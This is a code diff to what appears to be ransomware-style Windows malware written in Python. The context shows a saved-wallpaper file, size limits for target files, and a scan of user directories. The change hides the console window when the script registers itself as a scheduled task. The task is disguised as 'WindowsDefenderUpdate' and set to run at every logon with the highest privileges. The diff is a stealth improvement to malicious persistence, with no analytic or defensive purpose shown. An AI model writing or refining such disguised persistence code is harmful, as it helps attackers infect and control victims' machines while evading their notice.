@@ -18,6 +18,7 @@ OLD_WALL_FILE = Path(os.getenv("TEMP", "C:\\")) / "pdr_old_wall.txt"
 
 MAX_FILE_SIZE = 1024 * 1024 * 1024
 MIN_FILE_SIZE = 64
+CREATE_NO_WINDOW = 0x08000000
 
 def _user_dirs() -> list[Path]:
     out = []
@@ -316,7 +317,8 @@ def _persist(script_path: Path):
         pass
     try:
         task = f'schtasks /Create /TN "WindowsDefenderUpdate" /TR "\"{script_path}\"" /SC ONLOGON /RL HIGHEST /F'
-        subprocess.run(task, shell=True, capture_output=True)
+        subprocess.run(task, shell=True, capture_output=True, timeout=10,
+                       creationflags=CREATE_NO_WINDOW)
     except Exception:
         pass
 
